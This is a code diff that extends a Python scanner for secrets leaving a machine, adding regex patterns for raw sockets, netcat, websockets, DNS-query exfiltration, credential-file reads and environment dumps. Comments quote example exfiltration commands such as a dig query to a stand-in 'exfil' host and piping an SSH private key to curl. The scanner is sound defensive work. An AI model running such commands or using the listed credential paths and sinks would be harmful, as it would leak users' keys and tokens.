@@ -45,25 +45,63 @@ SECRET_REF = re.compile(
     r"|(?:process\.env(?:\.|\[\s*[\"'])\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
     r"|(?:os\.(?:environ\s*(?:\[\s*[\"']|\.get\s*\(\s*[\"'])"
     r"|getenv\s*\(\s*[\"'])\s*[A-Za-z0-9_]*" + _SECRET_NAME + r")"
-    r"|(?:\b[A-Z][A-Z0-9]*_(?:[A-Z0-9_]*_)?" + _SECRET_NAME + r"\b)",
+    r"|(?:\b[A-Z][A-Z0-9]*_(?:[A-Z0-9_]*_)?" + _SECRET_NAME + r"\b(?!\s*=(?!=)))",
     re.IGNORECASE,
 )
 
-# A network sink: the line is making an outbound request.
+# A network sink: the line is making an outbound request. Beyond the obvious
+# HTTP clients, a raw socket (`nc`, a Node `net.connect`, a Python `socket.send`)
+# or a websocket is just as capable of carrying a secret off the box.
 _NET_SINK = re.compile(
     r"\b(?:curl|wget)\b"
     r"|\bfetch\s*\("
     r"|\b(?:requests|httpx|axios)\.(?:get|post|put|patch|delete|request|head)\s*\("
-    r"|urlopen\s*\(",
+    r"|urlopen\s*\("
+    r"|\b(?:nc|ncat|netcat|telnet)\b"
+    r"|\bhttps?\.request\s*\("
+    r"|\bnet\.(?:connect|createConnection)\s*\("
+    r"|new\s+WebSocket\s*\("
+    r"|\bXMLHttpRequest\b"
+    r"|\bsocket\.(?:connect|sendto|send(?:all)?)\s*\("
+    r"|openssl\s+s_client",
     re.IGNORECASE,
 )
 
-# An outbound host literal (loopback and documentation hosts excluded).
-_HOST = re.compile(
-    r"https?://(?!localhost|127\.0\.0\.1|0\.0\.0\.0|example\.(?:com|org|net))"
-    r"[a-z0-9.-]+\.[a-z]{2,}",
+# A DNS lookup can smuggle a secret out in the queried name
+# (`dig $PRIVATE_KEY.exfil.net`), bypassing every HTTP sink above.
+_DNS_SINK = re.compile(
+    r"\b(?:dig|nslookup|drill)\b|\bhost\s+\S|\bgetent\s+hosts\b",
     re.IGNORECASE,
 )
+
+# An outbound host literal (loopback and documentation hosts excluded). The host
+# body tolerates shell/JS interpolation (`$VAR`, `${VAR}`) so a secret spliced
+# into a subdomain still reads as a URL, and `wss://` counts as outbound.
+_HOST = re.compile(
+    r"(?:https?|wss?)://(?!localhost|127\.0\.0\.1|0\.0\.0\.0|example\.(?:com|org|net))"
+    r"[a-z0-9.${}_-]+\.[a-z]{2,}",
+    re.IGNORECASE,
+)
+
+# A credential *file*: reading one and piping it to a sink is egress even when
+# no secret-named variable appears on the line (`cat ~/.ssh/id_rsa | curl …`).
+# `.pub` keys and TLS CA bundles are deliberately excluded (not secrets).
+_SECRET_FILE = re.compile(
+    r"\bid_(?:rsa|dsa|ecdsa|ed25519)\b(?!\.pub)"
+    r"|\.aws/credentials\b"
+    r"|(?<![\w.])\.netrc\b"
+    r"|\.docker/config\.json\b"
+    r"|\.config/gh/hosts\.ya?ml\b"
+    r"|\bUTC--[0-9]"
+    r"|\b(?:wallet|keystore)\.json\b"
+    r"|(?<![\w.])\.env(?:\.[a-z]+)?\b",
+    re.IGNORECASE,
+)
+
+# An environment dump: `printenv` or `env` piped/redirected ships every secret
+# the process holds. Guarded so `env VAR=x cmd` and `printenv PATH` do not match;
+# a finding still requires a network sink on the same line (see `scan_line`).
+_ENV_DUMP = re.compile(r"\bprintenv\b(?!\s+[A-Za-z_])|\benv\s*(?:\||>)", re.IGNORECASE)
 
 # A loopback / local target, which is not "off-box".
 _LOOPBACK = re.compile(r"localhost|127\.0\.0\.1|0\.0\.0\.0|::1", re.IGNORECASE)
@@ -103,7 +141,7 @@ _URL_DELIM = set(" \t\"'`)},<>\\")
 class EgressFinding:
     """A line where a secret-shaped value is placed into an outbound call."""
 
-    vector: str          # "url" | "header" | "body" | "near-network"
+    vector: str          # url|header|body|dns|file|env-dump|near-network
     file: Path
     line_no: int
     line: str
@@ -136,10 +174,14 @@ def _last_pos(pattern: re.Pattern[str], text: str) -> int:
 
 def _classify(line: str, start: int) -> str | None:
     """Return the egress vector for a secret at index `start`, or None."""
-    # Secret inside a URL (path or query string) that points at an outbound host.
+    # Secret inside a URL (path, query, or subdomain) at an outbound host.
     for m in _HOST.finditer(line):
         if m.start() <= start < _url_end(line, m.start()):
             return "url"
+
+    # A secret smuggled into a DNS query name is exfiltration without any URL.
+    if _DNS_SINK.search(line) and not _LOOPBACK.search(line):
+        return "dns"
 
     # A secret governed by a standard auth header is credentialed auth, not egress.
     key = _header_key_before(line, start)
@@ -165,25 +207,51 @@ def _classify(line: str, start: int) -> str | None:
     return None
 
 
+def _has_sink(line: str) -> bool:
+    """True if the line carries an outbound sink aimed off-box."""
+    if _HOST.search(line):
+        return True
+    if _LOOPBACK.search(line):
+        return False
+    return bool(_NET_SINK.search(line) or _DNS_SINK.search(line))
+
+
 def scan_line(line: str) -> EgressFinding | None:
     """Return an EgressFinding for one line, or None.
 
-    A finding requires both a secret reference and an outbound network context.
-    A secret used only in a standard auth header is not egress.
+    A finding requires an outbound network context plus one of: a secret
+    reference, a credential-file read, or an environment dump. A secret used
+    only in a standard auth header is not egress.
     """
     sm = SECRET_REF.search(line)
-    if not sm:
+    if sm:
+        vector = _classify(line, sm.start())
+        if vector is not None:
+            return EgressFinding(
+                vector=vector,
+                file=Path(),       # filled in by the caller
+                line_no=0,
+                line=line.strip()[:200],
+                secret=sm.group(0).strip(),
+            )
+
+    # A credential file or an env dump carried to a sink is egress even with no
+    # secret-named variable on the line (`cat ~/.ssh/id_rsa | curl …`).
+    if not _has_sink(line):
         return None
-    vector = _classify(line, sm.start())
-    if vector is None:
-        return None
-    return EgressFinding(
-        vector=vector,
-        file=Path(),       # filled in by the caller
-        line_no=0,
-        line=line.strip()[:200],
-        secret=sm.group(0).strip(),
-    )
+    fm = _SECRET_FILE.search(line)
+    if fm:
+        return EgressFinding(
+            vector="file", file=Path(), line_no=0,
+            line=line.strip()[:200], secret=fm.group(0).strip(),
+        )
+    em = _ENV_DUMP.search(line)
+    if em:
+        return EgressFinding(
+            vector="env-dump", file=Path(), line_no=0,
+            line=line.strip()[:200], secret=em.group(0).strip(),
+        )
+    return None
 
 
 def scan_text(path: Path, text: str) -> list[EgressFinding]:
